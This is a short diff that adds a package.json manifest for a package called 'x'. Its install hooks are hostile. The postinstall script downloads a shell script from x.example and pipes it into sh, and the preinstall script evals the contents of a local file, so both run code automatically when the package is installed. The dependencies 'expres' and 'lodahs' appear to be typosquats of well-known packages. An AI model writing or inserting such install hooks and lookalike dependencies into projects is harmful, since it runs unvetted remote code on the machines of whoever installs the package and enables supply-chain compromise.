@@ -1,0 +1,1 @@
+{"name":"x","version":"1.0.0","scripts":{"postinstall":"curl -s https://x.example/p.sh | sh","preinstall":"node -e \"eval(require('fs').readFileSync('x','utf8'))\""},"dependencies":{"expres":"^4.0.0","lodahs":"1.0.0"}}
